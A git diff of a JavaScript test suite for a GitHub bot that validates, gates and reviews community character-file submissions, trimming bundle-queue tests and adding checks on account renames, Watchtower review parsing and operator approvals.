@@ -4,13 +4,13 @@ import assert from "node:assert/strict";
 import { readdirSync, readFileSync } from "node:fs";
 import { runInNewContext } from "node:vm";
 import { STATS_URL, contributorRows, createContributorLookup, createOwnedCharacterLookup, oogatron } from "../src/contributor-policy.js";
-import { defaultAdditions, missingCharacters, characterSource, retiredCharacters, queuedDefaults } from "../../scripts/sync-characters.mjs";
-import { checkCharacterIdentities, identityAdvice } from "../../scripts/contributor-pr.mjs";
+import { defaultAdditions, missingCharacters, characterSource, retiredCharacters } from "../../scripts/sync-characters.mjs";
+import { checkCharacterIdentities, identityAdvice, mergedPull } from "../../scripts/contributor-pr.mjs";
 import { declaredIdentity, mayAuthorIdentity } from "../../scripts/character-identity.mjs";
 import { CharacterRejection, parseSafeCharacter, scanCharacter, screenFinding, safeCharacterSource, checkOwner, isGitHubDisplayRename } from "../../scripts/character-safety.mjs";
-import { HOSTED_CAST, LANES, MAINTAINER_UPDATES, checkHosting, digest, due, inspectSubmission, manifestPath, readManifest, queuedCharacters, reviewDecision, trustedHead } from "../../scripts/character-submissions.mjs";
+import { HOSTED_CAST, MAINTAINER_UPDATES, checkHosting, digest, inspectSubmission, trustedHead } from "../../scripts/character-submissions.mjs";
 import { createCoordinator, runAccountRenameChecks } from "../../scripts/character-bundles.mjs";
-import { BOT, OPERATORS, isOperator } from "../../scripts/character-operators.mjs";
+import { OPERATORS, isOperator } from "../../scripts/character-operators.mjs";
 import { inspectAccountRename, onlyAccountLoginChanged } from "../../scripts/character-account-rename.mjs";
 import { createGitHub } from "../../scripts/character-github.mjs";
 import { snapshotRename, refreshRenameSnapshot } from "../../scripts/account-rename-snapshot.mjs";
@@ -376,11 +376,15 @@ test("same-ID account rename rejects mixed diffs, reverted code changes and stal
     { handle: "Bitcoin-Bill", github: "Bitcoin-Bill" }, OPERATORS[0].login, true), /separate maintainer-reviewed PR/);
 });
 
-test("verified account-rename checks pass without a second operator's approval and perform no bundle or merge writes", async () => {
+test("verified account-rename checks pass without a second operator's approval and write only statuses", async () => {
   const f = accountRenameFixture(), coordinator = createCoordinator(f.gh, "private-app[bot]");
   const gate = () => f.calls.filter((call) => call.data?.context === "Character bundle safety").at(-1)?.data.state;
+  const list = f.gh.list;
+  f.gh.list = async url => { assert.equal(url, "pulls/7/commits"); return list(url); };
   assert.equal(await runAccountRenameChecks(coordinator, { action: "synchronize", pull_request: { number: 7 } }), true);
   assert.equal(gate(), "success");
+  assert.equal(f.calls.at(-1).data.description, "Verified account rename PR #7; merge manually");
+  f.gh.list = list;
   await runAccountRenameChecks(coordinator, { workflow_run: { event: "pull_request_review" } }); assert.equal(gate(), "success");
   await runAccountRenameChecks(coordinator, { schedule: "17,37,57 * * * *" }); assert.equal(gate(), "success");
   f.account.id = 123;
@@ -400,7 +404,7 @@ test("verified account-rename checks pass without a second operator's approval a
 test("rename refresh failures leave unidentified PR statuses untouched but identified renames fail closed", async () => {
   for (const scenario of ["timeout", "5xx", "truncated", "file", "declaration"]) {
     const f = accountRenameFixture(), api = f.gh.api, file = f.gh.file;
-    // An ordinary code PR or bot bundle must keep its required statuses, even
+    // An ordinary code or bot PR must keep its required statuses, even
     // when discovery fails before the refresh can tell which kind of PR it is.
     f.diffFiles = [{ filename: "README.md", status: "modified" }];
     if (scenario === "5xx") f.pr.user = { login: "private-app[bot]", type: "Bot" };
@@ -488,27 +492,17 @@ test("rule: an Ooga is named by its owner's GitHub login, and the rename command
     await assert.rejects(checkHosting(gh, { handle }), /ooga-characters/);
 });
 
-test("verified account rename refuses competing queued work and another character's login", async () => {
-  const f = accountRenameFixture(), bot = "private-app[bot]", queueHead = "d".repeat(40);
-  const bundle = { number: 9, state: "open", user: { login: bot }, base: { ref: "rock", repo: { full_name: f.repo } },
-    head: { sha: queueHead, ref: "automation/characters-manual-test", repo: { full_name: f.repo } } };
-  const api = f.gh.api, list = f.gh.list, file = f.gh.file;
-  f.gh.api = async (url, ...rest) => url === "pulls/9" ? bundle
-    : url === `commits/${queueHead}` ? { author: { login: bot }, commit: { verification: { verified: true } } } : api(url, ...rest);
-  f.gh.list = async (url) => url === "pulls?state=open&base=rock" ? [f.pr, bundle] : list(url);
-  f.gh.file = async (ref, path) => ref === queueHead ? { sha: queueHead, source: path === manifestPath("manual")
-    ? JSON.stringify({ version: 1, lane: "manual", openedOn: "2026-11-04", entries: [{ path: f.path, pr: 5, head: "e".repeat(40),
-      base: "c".repeat(40), hash: digest(f.base), author: "owner", lane: "manual" }] }) : f.base } : file(ref, path);
-  const coordinator = createCoordinator(f.gh, bot);
-  await assert.rejects(() => coordinator.accountRename(7), /competing queued/);
-  f.gh.list = list; f.gh.file = async (ref, path) => path === "src/characters/other.js"
+test("verified account rename refuses another character's login", async () => {
+  const f = accountRenameFixture(), file = f.gh.file;
+  const coordinator = createCoordinator(f.gh, "private-app[bot]");
+  f.gh.file = async (ref, path) => path === "src/characters/other.js"
     ? { source: 'BL.characters.add({handle:"Bitclank-Bill"});' } : file(ref, path);
   f.gh.tree = async () => new Map([[f.path, {}], ["src/characters/other.js", {}]]);
   await assert.rejects(() => coordinator.accountRename(7), /different character file/);
   assert.ok(f.calls.filter((call) => call.method && call.method !== "GET").every((call) => call.url.startsWith("statuses/")));
 });
 
-test("daily character intake accepts only bounded data and never executes source", () => {
+test("plain character data is bounded and never executes source", () => {
   const source = characterSource({ handle: "owner", joined: 1, lastCommit: 2 });
   const accepted = scanCharacter(source);
   assert.equal(accepted.lane, "daily");
@@ -554,133 +548,15 @@ test("appearance edits need the owner too, aliases preserve ownership and identi
   assert.throws(() => checkOwner({ handle: "cave-name", github: "other" }, previous, "maintainer", true), CharacterRejection);
 });
 
-test("hourly gates are UTC, never merge empty or manual bundles, and reused bundles wait for their new hour", () => {
-  const state = { lane: "daily", openedOn: "2026-10-04", entries: [{}] };
-  assert.equal(due(state, new Date("2026-10-04T23:59:59Z")), false);
-  assert.equal(due(state, new Date("2026-10-05T00:00:00Z")), true);
-  assert.equal(due({ ...state, entries: [] }, new Date("2026-10-05T00:30:00Z")), false);
-  assert.equal(due({ ...state, lane: "manual" }, new Date("2026-10-05T00:30:00Z")), false);
-  assert.equal(due({ ...state, lane: "rename" }, new Date("2026-10-05T00:30:00Z")), false);
-  assert.equal(due({ ...state, openedOn: "2026-10-05" }, new Date("2026-10-05T00:30:00Z")), false);
-  // Hourly cutoffs: a bundle opened in one UTC hour is due from the next, and a day-only manifest from before them
-  // is due from the following day's first hour, as it always was.
-  const hourly = { ...state, openedOn: "2026-10-05T13" };
-  assert.equal(due(hourly, new Date("2026-10-05T13:59:59Z")), false);
-  assert.equal(due(hourly, new Date("2026-10-05T14:00:00Z")), true);
-  assert.equal(due({ ...hourly, entries: [] }, new Date("2026-10-05T15:00:00Z")), false);
-  assert.equal(readManifest(JSON.stringify({ version: 1, lane: "daily", openedOn: "2026-10-05T13", entries: [] }), "daily").openedOn, "2026-10-05T13");
-  assert.throws(() => readManifest(JSON.stringify({ version: 1, lane: "daily", openedOn: "2026-10-05T1", entries: [] }), "daily"));
-  assert.throws(() => readManifest(JSON.stringify({ version: 1, lane: "daily", openedOn: "2026-10-04", entries: [{ path: "../auth.js" }] }), "daily"));
-});
-
-test("empty bundle identity checks pass only for validated placeholders and still reject reconciliation", async (t) => {
-  const repo = "example/land", bot = "private-app[bot]", rock = "a".repeat(40), head = "b".repeat(40), blob = "c".repeat(40);
-  const saved = Object.fromEntries(["GITHUB_REPOSITORY", "GITHUB_TOKEN", "CHARACTER_BOT_LOGIN"].map((key) => [key, process.env[key]]));
-  Object.assign(process.env, { GITHUB_REPOSITORY: repo, GITHUB_TOKEN: "test-token", CHARACTER_BOT_LOGIN: bot });
-  t.after(() => { for (const [key, value] of Object.entries(saved)) { if (value === undefined) delete process.env[key]; else process.env[key] = value; } });
-  let lane = "daily", verified = true, unexpected = false;
-  t.mock.method(globalThis, "fetch", async (url) => {
-    const path = url.slice(`https://api.github.com/repos/${repo}/`.length);
-    const source = JSON.stringify({ version: 1, lane, openedOn: "2026-10-04", entries: [] });
-    let data;
-    if (path === "git/ref/heads/rock") data = { object: { sha: rock } };
-    else if (path === "commits/merged") data = { parents: [{ sha: rock }] };
-    else if (path === `git/trees/${head}?recursive=1`) data = { tree: [{ path: manifestPath(lane), type: "blob", mode: "100644", sha: blob, size: source.length }] };
-    else if (path === `git/blobs/${blob}`) data = { encoding: "base64", size: source.length, content: Buffer.from(source).toString("base64") };
-    else if (path === `commits/${head}`) data = { author: { login: bot }, commit: { verification: { verified } } };
-    else if (path === `compare/${rock}...${head}`) data = { files: [{ filename: unexpected ? "worker/src/auth.js" : manifestPath(lane), status: "added" }] };
-    else if (path === `git/trees/${rock}?recursive=1`) data = { tree: [] };
-    else throw new Error(`Unexpected request: ${path}`);
-    return new Response(JSON.stringify(data));
-  });
-  for (lane of LANES) {
-    const pr = { user: { login: bot }, head: { sha: head, ref: `automation/characters-${lane}-abc`, repo: { full_name: repo } },
-      base: { ref: "rock", repo: { full_name: repo } }, merge_commit_sha: "merged" };
-    assert.deepEqual(await checkCharacterIdentities(pr), []);
-    await assert.rejects(checkCharacterIdentities(pr, true), /Empty character bundle/);
-    verified = false;
-    await assert.rejects(checkCharacterIdentities(pr), /not a verified commit/);
-    verified = true;
-    unexpected = true;
-    await assert.rejects(checkCharacterIdentities(pr), /unexpected files/);
-    unexpected = false;
+test("rule: the operator login and numeric ID must both belong to a human operator", () => {
+  for (const user of OPERATORS) {
+    assert.equal(isOperator({ ...user, type: "User" }), true);
+    assert.equal(isOperator({ ...user, id: 1 }), false);
+    assert.equal(isOperator({ ...user, type: "Bot" }), false);
   }
 });
 
-test("manual bundles require current-head operator approval and respect dismissal or requested changes", async () => {
-  const pr = { number: 1, user: { login: "app[bot]" }, head: { sha: "current" } };
-  const operator = { ...OPERATORS[0], type: "User" };
-  let reviews = [{ user: operator, state: "APPROVED", commit_id: "old" }];
-  const gh = { list: async () => reviews, api: async () => ({ role_name: "maintain" }) };
-  assert.equal((await reviewDecision(gh, pr)).approved, false);
-  reviews[0].commit_id = "current";
-  assert.equal((await reviewDecision(gh, pr)).approved, true);
-  reviews.push({ user: operator, state: "DISMISSED", commit_id: "current" });
-  assert.equal((await reviewDecision(gh, pr)).approved, false);
-  reviews = [{ user: { login: "writer" }, state: "APPROVED", commit_id: "current" }];
-  assert.equal((await reviewDecision(gh, pr)).approved, false);
-  reviews.push({ user: operator, state: "CHANGES_REQUESTED", commit_id: "current" });
-  assert.equal((await reviewDecision(gh, pr)).changesRequested, true);
-  for (const user of OPERATORS) assert.equal(isOperator({ ...user, type: "User" }), true);
-  assert.equal(isOperator({ ...operator, id: 1 }), false);
-  assert.equal(isOperator({ ...operator, type: "Bot" }), false);
-  reviews = [{ user: { ...operator, id: 1 }, state: "APPROVED", commit_id: "current" }];
-  assert.equal((await reviewDecision(gh, pr)).approved, false);
-});
-
-test("Actions-token merges explicitly dispatch the post-merge build and recover without duplicate dispatches", async () => {
-  const bot = "github-actions[bot]", repo = "example/land", comments = [], calls = [];
-  const pr = { number: 3, merged_at: "2026-10-05T00:00:00Z", merged_by: { login: bot }, merge_commit_sha: "a".repeat(40),
-    user: { login: bot }, head: { ref: "automation/characters-daily-abc", repo: { full_name: repo } }, base: { repo: { full_name: repo } } };
-  const gh = { repo, list: async () => comments, api: async (path, method, data) => {
-    calls.push({ path, method, data });
-    if (path === "issues/3/comments") comments.push({ user: { login: bot }, body: data.body });
-  } };
-  const coordinator = createCoordinator(gh, bot);
-  await coordinator.deployMerged({ ...pr, merged_by: { login: "w-s-bitcoin" } });
-  assert.equal(calls.length, 0); // Human merges already produce a push workflow.
-  await coordinator.deployMerged(pr);
-  await coordinator.deployMerged(pr);
-  const dispatches = calls.filter((call) => call.path.endsWith("/dispatches"));
-  assert.equal(dispatches.length, 1);
-  assert.deepEqual(dispatches[0].data, { ref: "rock", inputs: { merge_sha: pr.merge_commit_sha } });
-  await createCoordinator(gh, "private-app[bot]").deployMerged({ ...pr, user: { login: "private-app[bot]" }, merged_by: { login: "private-app[bot]" } });
-  assert.equal(calls.filter((call) => call.path.endsWith("/dispatches")).length, 1); // App merges already emit push events.
-});
-
-test("an otherwise validated overdue daily bundle never calls merge when conflicted or its mergeability is unknown", async () => {
-  const bot = "github-actions[bot]", repo = "example/land", rock = "a".repeat(40), sourceHead = "b".repeat(40), head = "c".repeat(40);
-  const path = "src/characters/owner.js", source = safeCharacterSource({ handle: "owner", joined: 1, lastCommit: 2 });
-  const entry = { pr: 7, head: sourceHead, author: "owner", path, base: null, hash: digest(source), lane: "daily" };
-  const state = { version: 1, lane: "daily", openedOn: "2026-10-03", entries: [entry] };
-  const bundle = { number: 8, user: { login: bot }, mergeable: false, mergeable_state: "dirty",
-    head: { sha: head, ref: "automation/characters-daily-round", repo: { full_name: repo } }, base: { ref: "rock", repo: { full_name: repo } } };
-  let merges = 0;
-  const gh = { repo, tree: async () => new Map(),
-    list: async (url) => url.endsWith("/reviews") ? [] : [bundle],
-    file: async (sha, filename) => sha === rock ? null : filename === manifestPath("daily") ? { source: JSON.stringify(state) } : { source, sha },
-    api: async (url, method) => {
-      if (url === "git/ref/heads/rock") return { object: { sha: rock } };
-      if (url === "pulls/8") return bundle;
-      if (url === "pulls/7") return { number: 7, state: "closed", user: { login: "owner" }, base: { ref: "rock" }, head: { sha: sourceHead } };
-      if (url.startsWith("collaborators/")) return { permission: "read" };
-      if (url.startsWith("statuses/")) return {};
-      if (url === `commits/${head}`) return { author: { login: bot }, commit: { verification: { verified: true } } };
-      if (url === `commits/${sourceHead}?per_page=100`) return { author: { login: "owner" }, parents: [{ sha: rock }], files: [{ filename: path, status: "added" }] };
-      if (url.startsWith("compare/")) return { merge_base_commit: { sha: rock }, total_commits: 1, commits: [{ sha: sourceHead }], behind_by: 0,
-        files: [{ filename: path, status: "added" }, ...(url.endsWith(head) ? [{ filename: manifestPath("daily"), status: "added" }] : [])] };
-      if (url.endsWith("/merge") && method === "PUT") { merges++; return { merged: true }; }
-      throw new Error(`Unexpected API call ${url}`);
-    }
-  };
-  const coordinator = createCoordinator(gh, bot, () => new Date(NOW));
-  await assert.rejects(coordinator.mergeDaily(), /not mergeable/);
-  bundle.mergeable = null; bundle.mergeable_state = "unknown";
-  await assert.rejects(coordinator.mergeDaily(), /not mergeable/);
-  assert.equal(merges, 0);
-});
-
-test("the scanner checks earlier character revisions and extracts only character files from mixed PRs", async () => {
+test("the scanner checks earlier character revisions and flags mixed PRs", async () => {
   const path = "src/characters/owner.js", head = "a".repeat(40), old = "b".repeat(40), rock = "c".repeat(40), base = "d".repeat(40);
   const source = characterSource({ handle: "owner", joined: 1, lastCommit: 2 });
   let poisoned = true, author = "owner", current = null, proposed = source, permission = "read";
@@ -702,6 +578,8 @@ test("the scanner checks earlier character revisions and extracts only character
   assert.equal(accepted.mixed, true);
   assert.deepEqual(accepted.entries.map((entry) => entry.path), [path]);
   assert.equal(accepted.entries[0].lane, "daily");
+  assert.equal(accepted.entries[0].source, source, "the original file keeps its exact bytes");
+  await assert.rejects(inspectSubmission(gh, { head }, rock), /require a pull request/);
   current = { source: characterSource({ handle: "owner", joined: 1, lastCommit: 3 }), sha: "e".repeat(40) };
   await assert.rejects(inspectSubmission(gh, { pr: 7, head }, rock), /Character changed on rock/);
   current = null;
@@ -777,142 +655,28 @@ test("rename intake requires immutable operator authority and cosmetic-only hist
   await assert.rejects(lane, /Only the GitHub owner/);
 });
 
-test("rename migration preserves held custom submissions and needs fresh Watchtower review or operator approval", async () => {
+const submissionFixture = ({ lane = "manual", permission = "admin" } = {}) => {
   const repo = "example/land", bot = "private-app[bot]", rock = "a".repeat(40), sourceHead = "b".repeat(40);
-  const user = { ...OPERATORS[0], type: "User" }, path = "src/characters/owner.js", heldPath = "src/characters/held.js";
-  const heldSource = safeCharacterSource({ handle: "held", joined: 1, lastCommit: 2 });
-  const held = { pr: 9, head: "c".repeat(40), author: "held", path: heldPath, base: null, hash: digest(heldSource), lane: "manual" };
-  const old = { pr: 6, head: "d".repeat(40), author: user.login, path, base: rock, hash: digest(renameSource), lane: "manual" };
-  const files = new Map([[rock, new Map([[path, { source: renameBase, sha: rock }]])], [sourceHead, new Map([[path, { source: renameSource, sha: sourceHead }]])]]);
-  const prs = LANES.map((lane, i) => {
-    const head = String(i + 1).repeat(40), state = { version: 1, lane, openedOn: "2026-10-04", entries: lane === "manual" ? [held, old] : [] };
-    files.set(head, new Map([[manifestPath(lane), { source: JSON.stringify(state) }],
-      ...(lane === "manual" ? [[path, { source: renameSource }], [heldPath, { source: heldSource }]] : [])]));
-    return { number: i + 1, state: "open", user: { login: bot }, head: { sha: head, ref: `automation/characters-${lane}-round`, repo: { full_name: repo } }, base: { ref: "rock", repo: { full_name: repo } } };
-  });
-  const sourcePr = { number: 7, state: "open", user, head: { sha: sourceHead, ref: "rename", repo: { full_name: repo } }, base: { ref: "rock", repo: { full_name: repo } } };
-  const writes = [], statuses = new Map(); let sequence = 10, reviews = [];
-  const gh = { repo,
-    tree: async () => files.get(rock),
-    file: async (sha, name) => files.get(sha)?.get(name) || null,
-    list: async (url) => url.endsWith("/commits") ? [{ sha: sourceHead }] : url.endsWith("/reviews") ? reviews : url.endsWith("/comments") ? [] : prs,
-    commit: async (branch, expected, additions, deletions) => {
-      const pr = prs.find(row => row.head.ref === branch); assert.equal(pr.head.sha, expected);
-      assert.deepEqual(deletions, []); const next = new Map(files.get(expected));
-      for (const file of additions) next.set(file.path, { source: file.source });
-      const sha = String(sequence++).padStart(40, "0"); files.set(sha, next); pr.head.sha = sha;
-      writes.push({ branch, additions }); return sha;
-    },
-    api: async (url, method, data) => {
-      if (url === "git/ref/heads/rock") return { object: { sha: rock } };
-      if (url.startsWith("collaborators/")) return { permission: "admin" };
-      if (url.startsWith("statuses/")) { statuses.set(url + ":" + data.context, data.state); return {}; }
-      if (url.endsWith("/comments")) return {};
-      if (/^pulls\/\d+$/.test(url)) { const pr = Number(url.split("/")[1]) === 7 ? sourcePr : prs.find(row => row.number === Number(url.split("/")[1])); if (method === "PATCH") Object.assign(pr, data); return pr; }
-      if (url === `commits/${sourceHead}?per_page=100`) return { author: user, parents: [{ sha: rock }], files: [{ filename: path, status: "modified" }] };
-      if (url.startsWith("commits/")) return { author: { login: bot }, commit: { verification: { verified: true } } };
-      if (url.startsWith("compare/")) {
-        const sha = url.split("...")[1];
-        return { behind_by: 0, merge_base_commit: { sha: rock }, total_commits: 1, commits: [{ sha: sourceHead }],
-          files: [...files.get(sha)].filter(([name, file]) => file.source !== files.get(rock).get(name)?.source)
-            .map(([filename]) => ({ filename, status: filename === path ? "modified" : "added" })) };
-      }
-      throw new Error(`Unexpected request ${url}`);
-    }
-  };
-  const coordinator = createCoordinator(gh, bot, () => new Date(NOW));
-  const manual = prs[1], rename = prs[2], queued = files.get(manual.head.sha).get(path);
-  queued.source += "\n";
-  await assert.rejects(coordinator.intake({ pr: 7, head: sourceHead }), /differs from its verified source/);
-  assert.equal(writes.length, 0);
-  queued.source = renameSource;
-  await coordinator.intake({ pr: 7, head: sourceHead });
-  const manualFiles = files.get(manual.head.sha), renameFiles = files.get(rename.head.sha);
-  assert.deepEqual(JSON.parse(manualFiles.get(manifestPath("manual")).source).entries, [held]);
-  assert.equal(manualFiles.get(heldPath).source, heldSource);
-  assert.equal(manualFiles.get(path).source, renameBase);
-  assert.equal(renameFiles.get(path).source, renameSource);
-  assert.equal(JSON.parse(renameFiles.get(manifestPath("rename")).source).entries[0].head, sourceHead);
-  assert.deepEqual([manual.title, rename.title], ["[Batch] Character updates (1 waiting) · maintainer review required",
-    "[Batch] Character display names (1 waiting) · Watchtower review and auto-merge"], "a title counts what waits after an entry arrives or leaves");
-  assert.equal(sourcePr.state, "closed");
-  const gate = () => statuses.get(`statuses/${rename.head.sha}:Character bundle safety`);
-  assert.equal(gate(), "pending");
-  const report = { user, state: "COMMENTED", commit_id: rename.head.sha,
-    body: `### Watchtower\n**Verdict:** \`No required fixes\`\n<!-- watchtower:reviewed=${rename.head.sha} -->` };
-  reviews = [report];
-  await coordinator.intake({ pr: rename.number }); assert.equal(gate(), "success");
-  assert.equal((await reviewDecision(gh, rename, "manual")).watchtower, false);
-  for (const change of [{ commit_id: "old" }, { state: "DISMISSED" }, { user: { ...user, id: 1 } },
-    { user: OPERATORS[1] }, { body: report.body.replace(rename.head.sha, "old") },
-    { body: report.body.replace("No required fixes", "1 required fix") },
-    { body: report.body + "\n**Verdict:** `1 required fix`" }]) {
-    reviews = [{ ...report, ...change }];
-    await coordinator.intake({ pr: rename.number }); assert.equal(gate(), "pending");
-  }
-  reviews = [report, { ...report, body: report.body.replace("No required fixes", "1 required fix") }];
-  await coordinator.intake({ pr: rename.number }); assert.equal(gate(), "pending");
-  const revoked = { ...gh, api: async () => ({ permission: "read" }) };
-  reviews = [report];
-  assert.equal((await reviewDecision(revoked, rename, "rename")).watchtower, false);
-  reviews = [{ user, state: "APPROVED", commit_id: "old" }];
-  await coordinator.intake({ pr: rename.number }); assert.equal(gate(), "pending");
-  reviews[0].commit_id = rename.head.sha;
-  await coordinator.intake({ pr: rename.number }); assert.equal(gate(), "success");
-  reviews[0].state = "CHANGES_REQUESTED";
-  reviews.push(report);
-  // The held submission's source is deliberately unavailable in this fixture.
-  // Report its failed validation while still refreshing the rename gate.
-  await assert.rejects(coordinator.refreshReviews()); assert.equal(gate(), "pending");
-  assert.equal(writes.length, 2);
-});
-
-// One owner's custom character queued from PR 6, and a newer version arriving in PR 7. The owner is a maintainer
-// unless `permission` says otherwise: nobody else's Ooga changes by PR.
-const pacingFixture = ({ author = "owner", versions = { day: "2026-10-04", count: 1 }, queuedAt = "2026-10-04T08:00:00.000Z", queued = () => ({}), lane = "manual", records = () => ({}), none = false, merged = null, permission = "admin" } = {}) => {
-  const repo = "example/land", bot = "private-app[bot]", rock = "a".repeat(40), sourceHead = "b".repeat(40), oldHead = "d".repeat(40);
   const path = "src/characters/owner.js", owner = { login: "owner", id: 42, type: "User" };
   const base = lane === "daily" ? safeCharacterSource({ handle: "owner", github: "owner", joined: 1, lastCommit: 2 }) : renameBase;
-  const v1 = base.replace("lastCommit: 2", "lastCommit: 3"), v2 = base.replace("lastCommit: 2", "lastCommit: 4");
-  const old = { pr: 6, head: oldHead, author, path, base: rock, hash: digest(v1), lane, queuedAt, versions, ...queued({ v2 }) };
+  const v2 = base.replace("lastCommit: 2", "lastCommit: 4");
   const files = new Map([[rock, new Map([[path, { source: base, sha: rock }]])], [sourceHead, new Map([[path, { source: v2, sha: sourceHead }]])]]);
-  const prs = LANES.filter((lane) => lane !== merged).map((lane) => {
-    const i = LANES.indexOf(lane);
-    const record = records({ v1, v2, rock })[lane], head = String(i + 1).repeat(40);
-    const state = { version: 1, lane, openedOn: "2026-10-04", entries: lane === old.lane && !none ? [old] : [], ...(record ? { withdrawn: { [path]: { path, author: "owner", base: rock, lane, ...record } } } : {}) };
-    files.set(head, new Map([[manifestPath(lane), { source: JSON.stringify(state) }], ...(lane === old.lane && !none ? [[path, { source: v1 }]] : [])]));
-    return { number: i + 1, state: "open", user: { login: bot }, head: { sha: head, ref: `automation/characters-${lane}-round`, repo: { full_name: repo } }, base: { ref: "rock", repo: { full_name: repo } } };
-  });
   const sourcePr = { number: 7, state: "open", user: owner, head: { sha: sourceHead, ref: "ooga", repo: { full_name: "owner/land" } }, base: { ref: "rock", repo: { full_name: repo } } };
-  if (merged) {
-    const record = records({ v1, v2, rock })[merged];
-    files.get(rock).set(manifestPath(merged), { source: JSON.stringify({ version: 1, lane: merged, openedOn: "2026-10-03", entries: [],
-      withdrawn: { [path]: { path, author: "owner", base: rock, lane: merged, ...record } } }) });
-  }
-  const branches = new Map();
-  const writes = [], statuses = new Map(), comments = [], clock = { now: NOW };
-  let sequence = 10, reviews = [];
+  const statuses = new Map();
   const gh = { repo,
     tree: async () => files.get(rock),
     file: async (sha, name) => files.get(sha)?.get(name) || null,
-    list: async (url) => url.startsWith("pulls?state=closed") ? [] : url.endsWith("/commits") ? [{ sha: sourceHead }] : url.endsWith("/reviews") ? reviews : url.endsWith("/comments") ? [] : prs,
-    commit: async (branch, expected, additions, deletions) => {
-      const pr = prs.find(row => row.head.ref === branch); assert.equal(pr ? pr.head.sha : branches.get(branch), expected);
-      const next = new Map(files.get(expected));
-      for (const file of additions) next.set(file.path, { source: file.source });
-      for (const name of deletions) next.delete(name);
-      const sha = String(sequence++).padStart(40, "0"); files.set(sha, next); if (pr) pr.head.sha = sha; else branches.set(branch, sha);
-      writes.push({ branch, additions, deletions }); return sha;
+    list: async (url) => {
+      if (url.endsWith("/commits")) return [{ sha: sourceHead }];
+      if (url.endsWith("/reviews")) return [];
+      assert.fail(`Unexpected list ${url}`);
     },
-    api: async (url, method, data) => {
+    api: async (url, method = "GET", data) => {
+      if (url.startsWith("statuses/") && method === "POST") { statuses.set(url.slice(9) + ":" + data.context, data); return {}; }
+      assert.equal(method, "GET");
       if (url === "git/ref/heads/rock") return { object: { sha: rock } };
-      if (url.startsWith("git/ref/heads/")) { const sha = branches.get(decodeURIComponent(url.slice(14))); return sha ? { object: { sha } } : null; }
-      if (url === "git/refs" && method === "POST") { branches.set(data.ref.slice(11), data.sha); return { object: { sha: data.sha } }; }
-      if (url === "pulls" && method === "POST") { const pr = { ...data, number: 20 + prs.length, state: "open", user: { login: bot }, head: { sha: branches.get(data.head), ref: data.head, repo: { full_name: repo } }, base: { ref: "rock", repo: { full_name: repo } } }; prs.push(pr); return pr; }
-      if (url.startsWith("collaborators/")) return { permission: OPERATORS.some((op) => url.includes(op.login)) ? "admin" : permission };
-      if (url.startsWith("statuses/")) { statuses.set(url.slice(9) + ":" + data.context, data); return {}; }
-      if (url.endsWith("/comments")) { comments.push({ number: Number(url.split("/")[1]), body: data.body }); return {}; }
-      if (/^pulls\/\d+$/.test(url)) { const pr = Number(url.split("/")[1]) === 7 ? sourcePr : prs.find(row => row.number === Number(url.split("/")[1])); if (method === "PATCH") Object.assign(pr, data); return pr; }
+      if (url.startsWith("collaborators/")) return { permission };
+      if (url === "pulls/7") return sourcePr;
       if (url === `commits/${sourceHead}?per_page=100`) return { author: owner, parents: [{ sha: rock }], files: [{ filename: path, status: "modified" }] };
       if (url.startsWith("commits/")) return { author: { login: bot }, commit: { verification: { verified: true } } };
       if (url.startsWith("compare/")) {
@@ -924,20 +688,14 @@ const pacingFixture = ({ author = "owner", versions = { day: "2026-10-04", count
       throw new Error(`Unexpected request ${url}`);
     }
   };
-  const coordinator = createCoordinator(gh, bot, () => new Date(clock.now));
-  const bundle = () => prs.find((row) => row.head.ref.startsWith(`automation/characters-${lane}-`));
-  const manual = bundle();
-  return { gh, coordinator, manual, bundle, sourcePr, sourceHead, path, v2, files, writes, statuses, comments, clock,
-    entries: () => JSON.parse(files.get(bundle().head.sha).get(manifestPath(lane)).source).entries,
-    intake: () => coordinator.intake({ pr: 7, head: sourceHead }),
-    review: (on) => { reviews = on ? [{ user: { ...OPERATORS[0], type: "User" }, state: "APPROVED", commit_id: manual.head.sha }] : []; },
-    gate: () => statuses.get(`${manual.head.sha}:Character bundle safety`),
+  const coordinator = createCoordinator(gh, bot);
+  return { gh, coordinator, sourcePr, sourceHead, path, files, statuses,
     intakeStatus: () => statuses.get(`${sourceHead}:Character intake`) };
 };
 
 test("standalone character PRs keep the original fork and require a current clean Watchtower review", async () => {
   for (const lane of ["daily", "manual"]) {
-    const f = pacingFixture({ none: true, lane }), { gh, sourcePr, sourceHead: head } = f;
+    const f = submissionFixture({ lane }), { gh, sourcePr, sourceHead: head } = f;
     const reviews = [], list = gh.list;
     gh.list = async url => {
       if (url.endsWith("/reviews")) return reviews;
@@ -961,12 +719,20 @@ test("standalone character PRs keep the original fork and require a current clea
       await send({ workflow_run: { event: "pull_request_review", pull_requests: [{ number: 7 }] } });
       assert.equal(gate(), Object.keys(change).length ? "pending" : "success");
     }
+    for (const suffix of ["**Verdict:** No required fixes", "**Security:** Nothing suspicious"]) {
+      reviews.push({ ...report, body: report.body + "\n" + suffix });
+      await send({ pull_request: sourcePr });
+      assert.equal(gate(), "pending", "duplicate report fields fail closed");
+    }
     reviews.push({ ...report, body: report.body.replaceAll("`", "") });
     await send({ workflow_run: { event: "pull_request_review", pull_requests: [{ number: 7 }] } });
     assert.equal(gate(), "success", "Watchtower also posts plain text fields");
     reviews.push({ user: { ...OPERATORS[1], type: "User" }, state: "CHANGES_REQUESTED" });
     await send({ workflow_run: { event: "pull_request_review", pull_requests: [] } });
     assert.equal(gate(), "pending");
+    reviews.push({ user: { ...OPERATORS[1], type: "User" }, state: "DISMISSED" });
+    await send({ pull_request: sourcePr });
+    assert.equal(gate(), "success", "dismissal clears that operator's request for changes");
     f.files.get(head).set("src/js/crew.js", { source: "unrelated" });
     await send({ pull_request: sourcePr });
     assert.equal(f.intakeStatus().state, "failure");
@@ -975,13 +741,12 @@ test("standalone character PRs keep the original fork and require a current clea
     await send({ pull_request: sourcePr });
     assert.equal(f.intakeStatus().state, "failure");
     assert.equal(sourcePr.state, "open");
-    assert.deepEqual(f.writes, []);
-    assert.deepEqual(f.comments, []);
+    assert.equal(sourcePr.head.sha, head);
   }
 });
 
 test("rule: a player's changes to their Ooga in the cast are refused with one notice and prompt for all their PRs, and a maintainer's still land", async () => {
-  const f = pacingFixture({ none: true, permission: "read" }), { list, api } = f.gh, app = { login: "private-app[bot]" };
+  const f = submissionFixture({ permission: "read" }), { list, api } = f.gh, app = { login: "private-app[bot]" };
   const comments = new Map(), open = [f.sourcePr], closed = [], notices = (number) => comments.get(number) || [];
   let id = 1;
   f.gh.list = async (url) => /^issues\/\d+\/comments$/.test(url) ? notices(Number(url.split("/")[1]))
